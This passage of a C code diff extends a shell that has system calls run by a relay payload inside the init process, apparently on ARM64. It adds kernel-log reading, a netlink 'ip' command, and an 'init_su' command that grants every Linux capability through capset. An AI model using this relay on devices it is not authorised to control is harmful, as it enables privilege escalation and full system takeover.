+            "/sys/fs/pstore/console-ramoops-0",
+            "/sys/fs/pstore/console-ramoops",
+            NULL
+        };
+        for (int pi = 0; pstore_paths[pi]; pi++) {
+            uint8_t *pdata;
+            ssize_t psz = relay_read_file(sock, pstore_paths[pi], &pdata, 2 * 1024 * 1024);
+            if (psz > 0) {
+                char *start = (char *)pdata;
+                char *end = start + psz;
+                while (start < end) {
+                    if (g_sigint) { g_sigint = 0; break; }
+                    char *nl = (char *)memchr(start, '\n', (size_t)(end - start));
+                    size_t llen = nl ? (size_t)(nl - start) : (size_t)(end - start);
+                    char saved = start[llen];
+                    start[llen] = '\0';
+
+                    int show = 1;
+                    if (grep_pat && !strcasestr(start, grep_pat)) show = 0;
+                    if (exclude_pat && strcasestr(start, exclude_pat)) show = 0;
+
+                    if (show) printf("%s\n", start);
+
+                    start[llen] = saved;
+                    start += llen + (nl ? 1 : 0);
+                    if (!nl) break;
+                }
+                free(pdata);
+                fflush(stdout);
+                return 0;
+            }
+        }
+        fprintf(stderr, "dmesg: no pstore console-ramoops found\n");
+        return 1;
+    }
+
+    time_t boot_time = 0;
+    if (flag_T) {
+        uint8_t *udata;
+        ssize_t usz = relay_read_file(sock, "/proc/uptime", &udata, 256);
+        if (usz > 0) {
+            udata[usz] = '\0';
+            double uptime = 0;
+            sscanf((char *)udata, "%lf", &uptime);
+            boot_time = time(NULL) - (time_t)uptime;
+            free(udata);
+        }
+    }
+
+    int64_t fd = relay_openat(sock, "/dev/kmsg", MY_O_RDONLY | MY_O_NONBLOCK, 0);
+    if (fd < 0) {
+        fprintf(stderr, "dmesg: /dev/kmsg: %s\n", errno_str((int)(-fd)));
+        return 1;
+    }
+
+    static const char *fac_names[] = {
+        "kern", "user", "mail", "daemon", "auth", "syslog",
+        "lpr", "news", "uucp", "cron", "authpriv", "ftp",
+        NULL, NULL, NULL, NULL,
+        "local0","local1","local2","local3",
+        "local4","local5","local6","local7"
+    };
+    static const char *lev_names[] = {
+        "emerg","alert","crit","err","warn","notice","info","debug"
+    };
+
+    for (;;) {
         if (g_sigint) { g_sigint = 0; break; }
-        uint8_t buf[DATA_SIZE];
-        int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
+
+        uint8_t rec[DATA_SIZE];
+        int64_t n = relay_read(sock, fd, rec, DATA_SIZE - 1);
         if (n <= 0) break;
-        fwrite(buf, 1, (size_t)n, stdout);
-        if ((size_t)n < DATA_SIZE) break;
+        rec[n] = '\0';
+
+        char *line = (char *)rec;
+        char *semi = strchr(line, ';');
+        if (!semi) {
+            fwrite(rec, 1, (size_t)n, stdout);
+            continue;
+        }
+        *semi = '\0';
+        char *msg = semi + 1;
+
+        size_t mlen = strlen(msg);
+        if (mlen > 0 && msg[mlen - 1] == '\n') msg[--mlen] = '\0';
+
+        unsigned long pri = 0, seq = 0;
+        unsigned long long ts_usec = 0;
+        sscanf(line, "%lu,%lu,%llu", &pri, &seq, &ts_usec);
+
+        unsigned int lev = pri & 7;
+        unsigned int fac = (pri >> 3) & 0x1F;
+
+        if (!(level_mask & (1u << lev))) continue;
+        if (flag_k && fac != 0) continue;
+        if (grep_pat && !strcasestr(msg, grep_pat)) continue;
+        if (exclude_pat && strcasestr(msg, exclude_pat)) continue;
+
+        double ts_sec = (double)ts_usec / 1000000.0;
+
+        if (flag_r) {
+            const char *fn = (fac < 24 && fac_names[fac]) ? fac_names[fac] : "?";
+            printf("<%u>[%5.6f] %s.%s: %s\n", (unsigned)pri, ts_sec, fn,
+                   lev <= 7 ? lev_names[lev] : "?", msg);
+        } else if (flag_t) {
+            printf("%s\n", msg);
+        } else if (flag_T) {
+            time_t wall = boot_time + (time_t)(ts_usec / 1000000ULL);
+            struct tm *tm = localtime(&wall);
+            char tbuf[64];
+            strftime(tbuf, sizeof(tbuf), "%a %b %e %H:%M:%S %Y", tm);
+            printf("[%s] %s\n", tbuf, msg);
+        } else {
+            printf("[%5.6f] %s\n", ts_sec, msg);
+        }
     }
 
     relay_close(sock, fd);
     fflush(stdout);
+
+    if (flag_c) {
+        send_syscall(sock, SYS_syslog,
+            5, 0, 0, 0, 0, 0, 0, NULL, 0, NULL, 0);
+    }
+
     return 0;
 }
 
@@ -8955,7 +9493,6 @@ static int cmd_hexdump(int sock, int argc, char *argv[]) {
         }
         offset += (size_t)n;
         if (length >= 0) remaining -= n;
-        if ((size_t)n < want) break;
     }
     printf("%08zx\n", offset);
 
@@ -9085,7 +9622,6 @@ static int cmd_dd(int sock, int argc, char *argv[]) {
         total_bytes += (uint64_t)n;
         blocks_done++;
 
-        if ((size_t)n < bs) break;
     }
 
     if (stdout_mode) fflush(stdout);
@@ -9135,7 +9671,6 @@ static int cmd_sha256sum(int sock, int argc, char *argv[]) {
             int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
             if (n <= 0) break;
             sha256_update(&ctx, buf, (size_t)n);
-            if ((size_t)n < DATA_SIZE) break;
         }
         relay_close(sock, fd);
 
@@ -9171,7 +9706,6 @@ static int cmd_md5sum(int sock, int argc, char *argv[]) {
             int64_t n = relay_read(sock, fd, buf, DATA_SIZE);
             if (n <= 0) break;
             md5_update(&ctx, buf, (size_t)n);
-            if ((size_t)n < DATA_SIZE) break;
         }
         relay_close(sock, fd);
 
@@ -11283,6 +11817,192 @@ static int cmd_getcap(int sock, int argc, char *argv[]) {
     return 0;
 }
 
+/* ─────────────────────────────────────────────────────────────────────────
+ * init_su: Grant ALL 41 Linux capabilities (CAP_CHOWN..CAP_CHECKPOINT_RESTORE)
+ * to the init relay child process via the capset(2) syscall.
+ *
+ * Capability version 3 (0x20080522) splits the 64-bit cap bitmask into two
+ * 32-bit halves:
+ *   data[0] covers caps 0-31  → 0xFFFFFFFF (all 32 bits set)
+ *   data[1] covers caps 32-63 → 0x000001FF (bits 0-8 = caps 32-40)
+ *
+ * CAP_LAST_CAP = 40 (CAP_CHECKPOINT_RESTORE) as of Linux 5.9+.
+ * Bits above CAP_LAST_CAP are rejected by cap_validate_magic() in
+ * kernel/capability.c — so data[1] must NOT set bits above 8.
+ *
+ * All three capability sets are granted because each serves a distinct role:
+ *   - effective:    what the process can actually do right now
+ *   - permitted:    upper bound of what effective can be raised to
+ *   - inheritable:  caps preserved across execve() for cap-aware binaries
+ * Without all three, execve'd children may lose caps (cap_bprm_creds_from_file
+ * in commoncap.c intersects inheritable with permitted before granting).
+ *
+ * pid=0 in the header means "the calling process" — which is the relay child,
+ * the one executing syscalls on our behalf inside init's process group.
+ *
+ * The relay protocol FLAG_X0_DATA | FLAG_X1_DATA tells the relay payload to
+ * rebase x0 and x1 from data-buffer-relative offsets to absolute pointers
+ * before executing the SVC instruction.  This is necessary because capset(2)
+ * and capget(2) both take two pointer arguments:
+ *   x0 → __user_cap_header_struct*  (at data-buf offset 0)
+ *   x1 → __user_cap_data_struct[2]* (at data-buf offset 8, right after header)
+ * ───────────────────────────────────────────────────────────────────────── */
+static int cmd_initsu(int sock, int argc, char *argv[]) {
+    (void)argc;
+    (void)argv;
+
+    /* ── Named constants for capability v3 protocol ──
+     * _LINUX_CAPABILITY_VERSION_3 from include/uapi/linux/capability.h.
+     * Using version 3 is mandatory on 64-bit kernels — version 1/2 are
+     * deprecated and rejected by cap_validate_magic() on modern kernels. */
+    #define CAP_V3_VERSION  0x20080522u  /* _LINUX_CAPABILITY_VERSION_3 */
+    #define CAP_V3_HDR_SZ   8u           /* sizeof(__user_cap_header_struct): {u32 version, s32 pid} */
+    #define CAP_V3_DATA_SZ  24u          /* sizeof(__user_cap_data_struct) * 2: {u32 eff, perm, inh} × 2 */
+    #define CAP_BUF_TOTAL   (CAP_V3_HDR_SZ + CAP_V3_DATA_SZ)  /* 32 bytes: header + both data structs */
+
+    /* Full capability bitmasks:
+     * LOW  = caps 0-31:  all 32 bits set (CAP_CHOWN through CAP_LEASE)
+     * HIGH = caps 32-40: 9 bits set (CAP_AUDIT_CONTROL through CAP_CHECKPOINT_RESTORE)
+     * The kernel validates in commoncap.c cap_validate_magic():
+     *   (data[1].X & ~((1 << (CAP_LAST_CAP - 31)) - 1)) must equal 0
+     *   i.e., no bits above bit 8 in the high word may be set. */
+    #define CAP_FULL_LOW    0xFFFFFFFFu  /* caps 0-31: every capability in the low word */
+    #define CAP_FULL_HIGH   0x000001FFu  /* caps 32-40: 9 valid bits for the high word */
+
+    /* ── Build the 32-byte capset buffer ──
+     * Layout (little-endian, matching kernel struct packing on ARM64):
+     *
+     * Offset  Size  Field
+     * ──────  ────  ─────
+     *    0      4   header.version     = CAP_V3_VERSION (0x20080522)
+     *    4      4   header.pid         = 0 (self — the relay child process)
+     *    8      4   data[0].effective  = CAP_FULL_LOW  (0xFFFFFFFF)
+     *   12      4   data[0].permitted  = CAP_FULL_LOW  (0xFFFFFFFF)
+     *   16      4   data[0].inheritable= CAP_FULL_LOW  (0xFFFFFFFF)
+     *   20      4   data[1].effective  = CAP_FULL_HIGH (0x000001FF)
+     *   24      4   data[1].permitted  = CAP_FULL_HIGH (0x000001FF)
+     *   28      4   data[1].inheritable= CAP_FULL_HIGH (0x000001FF)
+     *
+     * Total: 32 bytes, well within DATA_SIZE (4032). */
+    uint8_t buf[CAP_BUF_TOTAL];
+    memset(buf, 0, sizeof(buf));
+
+    /* Header: version 3, pid 0 (self) */
+    pack_u32(buf + 0, CAP_V3_VERSION);
+    pack_u32(buf + 4, 0);  /* pid = 0 → operate on calling process (relay child) */
+
+    /* data[0]: caps 0-31 — set all three masks to full */
+    pack_u32(buf + 8,  CAP_FULL_LOW);   /* data[0].effective */
+    pack_u32(buf + 12, CAP_FULL_LOW);   /* data[0].permitted */
+    pack_u32(buf + 16, CAP_FULL_LOW);   /* data[0].inheritable */
+
+    /* data[1]: caps 32-40 — set all three masks to 0x1FF (9 bits) */
+    pack_u32(buf + 20, CAP_FULL_HIGH);  /* data[1].effective */
+    pack_u32(buf + 24, CAP_FULL_HIGH);  /* data[1].permitted */
+    pack_u32(buf + 28, CAP_FULL_HIGH);  /* data[1].inheritable */
+
+    /* ── Execute capset(2) ──
+     * Syscall signature: long capset(cap_user_header_t header, cap_user_data_t data)
+     *   x0 = pointer to header struct  → offset 0 in data buffer
+     *   x1 = pointer to data array     → offset CAP_V3_HDR_SZ (8) in data buffer
+     *
+     * FLAG_X0_DATA | FLAG_X1_DATA: the relay payload adds the data area's
+     * base address (page + DATA_OFFSET) to x0 and x1, converting our
+     * buffer-relative offsets into absolute pointers before the SVC.
+     * Without these flags, the kernel would receive invalid addresses. */
+    int64_t ret = send_syscall(sock, SYS_capset,
+                               0,                    /* x0: offset 0 → header */
+                               CAP_V3_HDR_SZ,        /* x1: offset 8 → data[0..1] */
+                               0, 0, 0, 0,           /* x2-x5: unused by capset */
+                               FLAG_X0_DATA | FLAG_X1_DATA,
+                               buf, sizeof(buf),
+                               NULL, 0);
+
+    if (ret < 0) {
+        fprintf(stderr, "init_su: capset failed: %s (errno %d)\n",
+                errno_str((int)(-ret)), (int)(-ret));
+        fprintf(stderr, "  Possible causes:\n");
+        fprintf(stderr, "  - EPERM: caller lacks CAP_SETPCAP in its permitted set\n");
+        fprintf(stderr, "  - EINVAL: bad version or bits above CAP_LAST_CAP set\n");
+        return 1;
+    }
+
+    printf("init_su: capset succeeded — all 41 capabilities granted\n");
+
+    /* ── Verification: read back capabilities with capget(2) ──
+     * capget(header*, datap*) fills the data[0..1] array with current caps.
+     * We send an 8-byte header as input (x0) and the kernel writes 24 bytes
+     * of capability data into the buffer at x1.
+     *
+     * The response comes back in the relay page at DATA_OFFSET.  send_syscall
+     * copies resp_page[DATA_OFFSET .. DATA_OFFSET+resp_max] into our resp_data
+     * buffer.  Since the kernel wrote data[0..1] at the absolute address
+     * derived from x1 (= data area base + CAP_V3_HDR_SZ = page+DATA_OFFSET+8),
+     * the response data[0] starts at resp_data[8], not resp_data[0].
+     * We request CAP_BUF_TOTAL (32) bytes to capture both the header area
+     * and the data area in one response read. */
+    uint8_t get_buf[CAP_BUF_TOTAL];
+    memset(get_buf, 0, sizeof(get_buf));
+    pack_u32(get_buf + 0, CAP_V3_VERSION);
+    pack_u32(get_buf + 4, 0);  /* pid = 0: read our own caps */
+
+    uint8_t resp[CAP_BUF_TOTAL];
+    memset(resp, 0, sizeof(resp));
+
+    int64_t vret = send_syscall(sock, SYS_capget,
+                                0,                   /* x0: offset 0 → header (input) */
+                                CAP_V3_HDR_SZ,       /* x1: offset 8 → data output area */
+                                0, 0, 0, 0,          /* x2-x5: unused */
+                                FLAG_X0_DATA | FLAG_X1_DATA,
+                                get_buf, sizeof(get_buf),
+                                resp, sizeof(resp));
+
+    if (vret < 0) {
+        fprintf(stderr, "init_su: capget verification failed: %s\n",
+                errno_str((int)(-vret)));
+        fprintf(stderr, "  (capset itself succeeded — caps were granted)\n");
+        return 0;  /* capset succeeded, verification is best-effort */
+    }
+
+    /* Parse the response: the kernel wrote data[0..1] at absolute address
+     * (data_area_base + 8).  send_syscall copies from resp_page[DATA_OFFSET],
+     * so our resp[] buffer mirrors the data area.  data[0] starts at resp[8],
+     * data[1] starts at resp[20]. */
+    uint32_t eff_lo  = unpack_u32(resp + 8);   /* data[0].effective */
+    uint32_t perm_lo = unpack_u32(resp + 12);  /* data[0].permitted */
+    uint32_t inh_lo  = unpack_u32(resp + 16);  /* data[0].inheritable */
+    uint32_t eff_hi  = unpack_u32(resp + 20);  /* data[1].effective */
+    uint32_t perm_hi = unpack_u32(resp + 24);  /* data[1].permitted */
+    uint32_t inh_hi  = unpack_u32(resp + 28);  /* data[1].inheritable */
+
+    printf("init_su: verification readback:\n");
+    printf("  effective:   0x%08x%08x\n", eff_hi, eff_lo);
+    printf("  permitted:   0x%08x%08x\n", perm_hi, perm_lo);
+    printf("  inheritable: 0x%08x%08x\n", inh_hi, inh_lo);
+
+    /* Validate that all 41 caps are actually set */
+    if (eff_lo == CAP_FULL_LOW && eff_hi == CAP_FULL_HIGH &&
+        perm_lo == CAP_FULL_LOW && perm_hi == CAP_FULL_HIGH &&
+        inh_lo == CAP_FULL_LOW && inh_hi == CAP_FULL_HIGH) {
+        printf("init_su: VERIFIED — all 41 capabilities active "
+               "(CAP_CHOWN..CAP_CHECKPOINT_RESTORE)\n");
+    } else {
+        printf("init_su: WARNING — some capabilities may not be set as expected\n");
+        printf("  expected effective:   0x%08x%08x\n", CAP_FULL_HIGH, CAP_FULL_LOW);
+        printf("  expected permitted:   0x%08x%08x\n", CAP_FULL_HIGH, CAP_FULL_LOW);
+        printf("  expected inheritable: 0x%08x%08x\n", CAP_FULL_HIGH, CAP_FULL_LOW);
+    }
+
+    #undef CAP_V3_VERSION
+    #undef CAP_V3_HDR_SZ
+    #undef CAP_V3_DATA_SZ
+    #undef CAP_BUF_TOTAL
+    #undef CAP_FULL_LOW
+    #undef CAP_FULL_HIGH
+
+    return 0;
+}
+
 /* ═══════════════════════════════════════════════════════════════════════════
  * NEW COMMANDS — Text/data processing (sha1sum, cksum, od, fold, factor, cal)
  * ═══════════════════════════════════════════════════════════════════════════ */
@@ -11914,7 +12634,7 @@ static int cmd_help(int sock, int argc, char *argv[]) {
     const char *proc_cmds[] = {"ps","kill","killall","pidof","pgrep","pkill","id","whoami",
         "uptime","free","uname","hostname","dmesg","date","sleep","nproc","printenv",
         "groups","logname","lsmod","vmstat","swaps","mountpoint","watch",
-        "nice","renice","ionice","taskset","ulimit","getcap","tty",NULL};
+        "nice","renice","ionice","taskset","ulimit","getcap","init_su","tty",NULL};
     for (int j = 0; proc_cmds[j]; j++) {
         for (int i = 0; commands[i].name; i++) {
             if (strcmp(commands[i].name, proc_cmds[j]) == 0)
@@ -14940,6 +15660,571 @@ static int cmd_dm(int sock, int argc, char *argv[]) {
 }
 
 /* ═══════════════════════════════════════════════════════════════════════════
+ * ip — netlink via relay (AF_NETLINK/NETLINK_ROUTE executed by init)
+ *
+ * All socket ops (socket, write, read, close) go through the relay so
+ * netlink runs in init with full capabilities. Parsing is client-side.
+ * Protocol reference: toybox toys/pending/ip.c, iproute2.
+ * ═══════════════════════════════════════════════════════════════════════════ */
+
+#include <linux/netlink.h>
+#include <linux/rtnetlink.h>
+#include <linux/if_addr.h>
+#include <linux/if_link.h>
+#include <linux/neighbour.h>
+#include <linux/fib_rules.h>
+#include <linux/if_arp.h>
+#include <net/if.h>
+
+#define MY_AF_NETLINK    16
+#define MY_SOCK_RAW      3
+#define MY_NETLINK_ROUTE 0
+
+static int64_t relay_nl_open(int sock) {
+    return send_syscall(sock, SYS_socket,
+        MY_AF_NETLINK, MY_SOCK_RAW, MY_NETLINK_ROUTE,
+        0, 0, 0, 0, NULL, 0, NULL, 0);
+}
+
+static int64_t relay_nl_dump(int sock, int64_t nlfd, int type, int family) {
+    struct { struct nlmsghdr nlh; struct rtgenmsg g; } req;
+    memset(&req, 0, sizeof(req));
+    req.nlh.nlmsg_len = sizeof(req);
+    req.nlh.nlmsg_type = (unsigned short)type;
+    req.nlh.nlmsg_flags = NLM_F_REQUEST | NLM_F_DUMP;
+    req.g.rtgen_family = (unsigned char)family;
+    return relay_write(sock, nlfd, &req, sizeof(req));
+}
+
+static struct rtattr *nl_rta(struct rtattr *rta, int len, unsigned short type) {
+    for (; RTA_OK(rta, len); rta = RTA_NEXT(rta, len))
+        if (rta->rta_type == type) return rta;
+    return NULL;
+}
+
+static const char *ip_scope_name(int scope) {
+    switch (scope) {
+        case 0:   return "global";
+        case 200: return "site";
+        case 253: return "link";
+        case 254: return "host";
+        case 255: return "nowhere";
+        default:  return "unknown";
+    }
+}
+
+static void nl_print_link_flags(unsigned int flags) {
+    printf("<");
+    int first = 1;
+    struct { unsigned int f; const char *n; } tab[] = {
+        {IFF_UP,"UP"}, {IFF_BROADCAST,"BROADCAST"}, {IFF_LOOPBACK,"LOOPBACK"},
+        {IFF_POINTOPOINT,"POINTOPOINT"}, {IFF_RUNNING,"RUNNING"},
+        {IFF_NOARP,"NOARP"}, {IFF_PROMISC,"PROMISC"},
+        {IFF_MULTICAST,"MULTICAST"}, {0x10000,"LOWER_UP"}, {0,NULL}
+    };
+    for (int i = 0; tab[i].n; i++) {
+        if (flags & tab[i].f) {
+            if (!first) printf(",");
+            printf("%s", tab[i].n);
+            first = 0;
+        }
+    }
+    printf(">");
+}
+
+/* ifindex→name map (built from RTM_GETLINK via relay) */
+#define MAX_IFACES 64
+static struct { int idx; char name[IFNAMSIZ]; } g_ifmap[MAX_IFACES];
+static int g_ifmap_count = 0;
+
+static const char *ifindex_to_name(int idx) {
+    for (int i = 0; i < g_ifmap_count; i++)
+        if (g_ifmap[i].idx == idx) return g_ifmap[i].name;
+    return "?";
+}
+
+/* Generic relay-based netlink dump reader.
+ * Reads responses via relay_read, calls handler for each nlmsghdr. */
+static int relay_nl_foreach(int rsock, int64_t nlfd,
+                            void (*handler)(struct nlmsghdr *, const char *),
+                            const char *dev_filter) {
+    int done = 0;
+    while (!done) {
+        uint8_t buf[DATA_SIZE];
+        int64_t n = relay_read(rsock, nlfd, buf, DATA_SIZE);
+        if (n <= 0) break;
+        unsigned int ulen = (unsigned int)n;
+        for (struct nlmsghdr *h = (struct nlmsghdr *)buf;
+             NLMSG_OK(h, ulen); h = NLMSG_NEXT(h, ulen)) {
+            if (h->nlmsg_type == NLMSG_DONE) { done = 1; break; }
+            if (h->nlmsg_type == NLMSG_ERROR) { done = 1; break; }
+            handler(h, dev_filter);
+        }
+    }
+    return 0;
+}
+
+/* ── RTM_GETLINK handler ──────────────────────────────────────────────────── */
+static void handle_link(struct nlmsghdr *h, const char *dev_filter) {
+    if (h->nlmsg_type != RTM_NEWLINK) return;
+    struct ifinfomsg *ifi = (struct ifinfomsg *)NLMSG_DATA(h);
+    int rlen = (int)(h->nlmsg_len - NLMSG_LENGTH(sizeof(*ifi)));
+    struct rtattr *base = IFLA_RTA(ifi);
+
+    char ifname[IFNAMSIZ] = {0};
+    struct rtattr *a = nl_rta(base, rlen, IFLA_IFNAME);
+    if (a) strncpy(ifname, (char *)RTA_DATA(a), IFNAMSIZ - 1);
+
+    if (g_ifmap_count < MAX_IFACES && ifname[0]) {
+        g_ifmap[g_ifmap_count].idx = ifi->ifi_index;
+        strncpy(g_ifmap[g_ifmap_count].name, ifname, IFNAMSIZ - 1);
+        g_ifmap_count++;
+    }
+
+    if (dev_filter && strcmp(ifname, dev_filter) != 0) return;
+
+    unsigned int mtu = 0;
+    a = nl_rta(base, rlen, IFLA_MTU);
+    if (a) mtu = *(unsigned int *)RTA_DATA(a);
+
+    char *qdisc = "?";
+    a = nl_rta(base, rlen, IFLA_QDISC);
+    if (a) qdisc = (char *)RTA_DATA(a);
+
+    char *state = "UNKNOWN";
+    a = nl_rta(base, rlen, IFLA_OPERSTATE);
+    if (a) {
+        switch (*(uint8_t *)RTA_DATA(a)) {
+            case 2: state = "DOWN"; break;
+            case 5: state = "DORMANT"; break;
+            case 6: state = "UP"; break;
+        }
+    }
+
+    printf("%d: %s: ", ifi->ifi_index, ifname);
+    nl_print_link_flags((unsigned int)ifi->ifi_flags);
+    printf(" mtu %u qdisc %s state %s", mtu, qdisc, state);
+    a = nl_rta(base, rlen, IFLA_TXQLEN);
+    if (a) printf(" qlen %u", *(unsigned int *)RTA_DATA(a));
+    printf("\n");
+
+    a = nl_rta(base, rlen, IFLA_ADDRESS);
+    if (a && RTA_PAYLOAD(a) == 6) {
+        uint8_t *m = (uint8_t *)RTA_DATA(a);
+        printf("    link/%s %02x:%02x:%02x:%02x:%02x:%02x",
+               ifi->ifi_type == ARPHRD_LOOPBACK ? "loopback" : "ether",
+               m[0],m[1],m[2],m[3],m[4],m[5]);
+        a = nl_rta(base, rlen, IFLA_BROADCAST);
+        if (a && RTA_PAYLOAD(a) == 6) {
+            uint8_t *b = (uint8_t *)RTA_DATA(a);
+            printf(" brd %02x:%02x:%02x:%02x:%02x:%02x",
+                   b[0],b[1],b[2],b[3],b[4],b[5]);
+        }
+        printf("\n");
+    }
+}
+
+/* ── RTM_GETADDR handler ──────────────────────────────────────────────────── */
+static void handle_addr(struct nlmsghdr *h, const char *dev_filter) {
+    if (h->nlmsg_type != RTM_NEWADDR) return;
+    struct ifaddrmsg *ifa = (struct ifaddrmsg *)NLMSG_DATA(h);
+    int rlen = (int)IFA_PAYLOAD(h);
+    struct rtattr *base = IFA_RTA(ifa);
+
+    const char *ifname = ifindex_to_name(ifa->ifa_index);
+    if (dev_filter && strcmp(ifname, dev_filter) != 0) return;
+
+    char addr[INET6_ADDRSTRLEN] = {0}, local[INET6_ADDRSTRLEN] = {0};
+    char brd[INET6_ADDRSTRLEN] = {0}, label[IFNAMSIZ] = {0};
+
+    struct rtattr *a;
+    a = nl_rta(base, rlen, IFA_ADDRESS);
+    if (a) inet_ntop(ifa->ifa_family, RTA_DATA(a), addr, sizeof(addr));
+    a = nl_rta(base, rlen, IFA_LOCAL);
+    if (a) inet_ntop(ifa->ifa_family, RTA_DATA(a), local, sizeof(local));
+    a = nl_rta(base, rlen, IFA_BROADCAST);
+    if (a) inet_ntop(ifa->ifa_family, RTA_DATA(a), brd, sizeof(brd));
+    a = nl_rta(base, rlen, IFA_LABEL);
+    if (a) strncpy(label, (char *)RTA_DATA(a), IFNAMSIZ - 1);
+
+    printf("    %s %s/%d",
+           ifa->ifa_family == AF_INET ? "inet" : "inet6",
+           local[0] ? local : addr, ifa->ifa_prefixlen);
+    if (brd[0]) printf(" brd %s", brd);
+    printf(" scope %s", ip_scope_name(ifa->ifa_scope));
+    if (ifa->ifa_flags & IFA_F_PERMANENT)  printf(" permanent");
+    else printf(" dynamic");
+    if (ifa->ifa_flags & IFA_F_SECONDARY)  printf(" secondary");
+    if (ifa->ifa_flags & IFA_F_DEPRECATED) printf(" deprecated");
+    if (ifa->ifa_flags & IFA_F_TENTATIVE)  printf(" tentative");
+    if (ifa->ifa_flags & IFA_F_TEMPORARY)  printf(" temporary");
+    printf("\n       valid_lft forever preferred_lft forever %s\n",
+           label[0] ? label : ifname);
+}
+
+/* ── RTM_GETROUTE handler ─────────────────────────────────────────────────── */
+static void handle_route(struct nlmsghdr *h, const char *filter) {
+    (void)filter;
+    if (h->nlmsg_type != RTM_NEWROUTE) return;
+    struct rtmsg *rtm = (struct rtmsg *)NLMSG_DATA(h);
+    if (rtm->rtm_table == RT_TABLE_LOCAL) return;
+
+    int rlen = (int)RTM_PAYLOAD(h);
+    char dst[INET6_ADDRSTRLEN] = {0}, gw[INET6_ADDRSTRLEN] = {0};
+    char src[INET6_ADDRSTRLEN] = {0};
+    int oif = 0, metric = 0;
+
+    for (struct rtattr *r = RTM_RTA(rtm); RTA_OK(r, rlen); r = RTA_NEXT(r, rlen)) {
+        switch (r->rta_type) {
+            case RTA_DST:     inet_ntop(rtm->rtm_family, RTA_DATA(r), dst, sizeof(dst)); break;
+            case RTA_GATEWAY: inet_ntop(rtm->rtm_family, RTA_DATA(r), gw, sizeof(gw)); break;
+            case RTA_PREFSRC: inet_ntop(rtm->rtm_family, RTA_DATA(r), src, sizeof(src)); break;
+            case RTA_OIF:     oif = *(int *)RTA_DATA(r); break;
+            case RTA_PRIORITY: metric = *(int *)RTA_DATA(r); break;
+        }
+    }
+
+    if (dst[0] && rtm->rtm_dst_len > 0) printf("%s/%d", dst, rtm->rtm_dst_len);
+    else printf("default");
+    if (gw[0]) printf(" via %s", gw);
+    if (oif) printf(" dev %s", ifindex_to_name(oif));
+    if (src[0]) printf(" src %s", src);
+    if (metric) printf(" metric %d", metric);
+    printf(" scope %s\n", ip_scope_name(rtm->rtm_scope));
+}
+
+/* ── RTM_GETNEIGH handler ─────────────────────────────────────────────────── */
+static void handle_neigh(struct nlmsghdr *h, const char *filter) {
+    (void)filter;
+    if (h->nlmsg_type != RTM_NEWNEIGH) return;
+    struct ndmsg *ndm = (struct ndmsg *)NLMSG_DATA(h);
+    int rlen = (int)(h->nlmsg_len - NLMSG_LENGTH(sizeof(*ndm)));
+    struct rtattr *base = (struct rtattr *)(((char *)ndm) + NLMSG_ALIGN(sizeof(*ndm)));
+
+    char addr[INET6_ADDRSTRLEN] = {0};
+    struct rtattr *a = nl_rta(base, rlen, NDA_DST);
+    if (a) inet_ntop(ndm->ndm_family, RTA_DATA(a), addr, sizeof(addr));
+    if (!addr[0]) return;
+
+    printf("%s dev %s", addr, ifindex_to_name(ndm->ndm_ifindex));
+    a = nl_rta(base, rlen, NDA_LLADDR);
+    if (a && RTA_PAYLOAD(a) == 6) {
+        uint8_t *m = (uint8_t *)RTA_DATA(a);
+        printf(" lladdr %02x:%02x:%02x:%02x:%02x:%02x",
+               m[0],m[1],m[2],m[3],m[4],m[5]);
+    }
+    int st = ndm->ndm_state;
+    if (st & NUD_REACHABLE)      printf(" REACHABLE");
+    else if (st & NUD_STALE)     printf(" STALE");
+    else if (st & NUD_DELAY)     printf(" DELAY");
+    else if (st & NUD_PROBE)     printf(" PROBE");
+    else if (st & NUD_FAILED)    printf(" FAILED");
+    else if (st & NUD_PERMANENT) printf(" PERMANENT");
+    else if (st & NUD_NOARP)     printf(" NOARP");
+    printf("\n");
+}
+
+/* ── RTM_GETRULE handler ──────────────────────────────────────────────────── */
+static void handle_rule(struct nlmsghdr *h, const char *filter) {
+    (void)filter;
+    if (h->nlmsg_type != RTM_NEWRULE) return;
+    struct fib_rule_hdr *frh = (struct fib_rule_hdr *)NLMSG_DATA(h);
+    int rlen = (int)(h->nlmsg_len - NLMSG_LENGTH(sizeof(*frh)));
+    struct rtattr *base = (struct rtattr *)(((char *)frh) + NLMSG_ALIGN(sizeof(*frh)));
+
+    int prio = 0;
+    struct rtattr *a = nl_rta(base, rlen, FRA_PRIORITY);
+    if (a) prio = *(int *)RTA_DATA(a);
+    printf("%d:\t", prio);
+
+    char src[INET6_ADDRSTRLEN] = {0};
+    a = nl_rta(base, rlen, FRA_SRC);
+    if (a && frh->src_len)
+        inet_ntop(frh->family, RTA_DATA(a), src, sizeof(src));
+    printf("from %s ", src[0] ? src : "all");
+
+    a = nl_rta(base, rlen, FRA_TABLE);
+    int table = a ? *(int *)RTA_DATA(a) : frh->table;
+    if (frh->action == FR_ACT_TO_TBL) {
+        if (table == RT_TABLE_MAIN) printf("lookup main");
+        else if (table == RT_TABLE_LOCAL) printf("lookup local");
+        else if (table == RT_TABLE_DEFAULT) printf("lookup default");
+        else printf("lookup %d", table);
+    } else if (frh->action == FR_ACT_UNREACHABLE) printf("unreachable");
+    else if (frh->action == FR_ACT_PROHIBIT) printf("prohibit");
+    printf("\n");
+}
+
+/* ── ip: main dispatcher ──────────────────────────────────────────────────── */
+static int cmd_ip(int sock, int argc, char *argv[]) {
+    const char *subcmd = NULL;
+    const char *dev_filter = NULL;
+    int family = 0;
+
+    for (int i = 1; i < argc; i++) {
+        if (strcmp(argv[i], "-4") == 0)       family = AF_INET;
+        else if (strcmp(argv[i], "-6") == 0)  family = AF_INET6;
+        else if (strcmp(argv[i], "-h") == 0 || strcmp(argv[i], "--help") == 0) {
+            printf("ip [-4|-6] <subcommand> [dev NAME]\n"
+                   "  addr   [show [dev NAME]]   addresses\n"
+                   "  link   [show [dev NAME]]   link status\n"
+                   "  route  [show]              routing table\n"
+                   "  neigh  [show]              neighbor/ARP table\n"
+                   "  rule   [show]              policy rules\n");
+            return 0;
+        } else if (strcmp(argv[i], "dev") == 0 && i + 1 < argc) {
+            dev_filter = argv[++i];
+        } else if (strcmp(argv[i], "show") == 0) {
+            /* skip */
+        } else if (!subcmd) {
+            subcmd = argv[i];
+        } else if (!dev_filter) {
+            dev_filter = argv[i];
+        }
+    }
+
+    /* Always build ifindex→name map via RTM_GETLINK through relay */
+    g_ifmap_count = 0;
+    int64_t nlfd = relay_nl_open(sock);
+    if (nlfd < 0) {
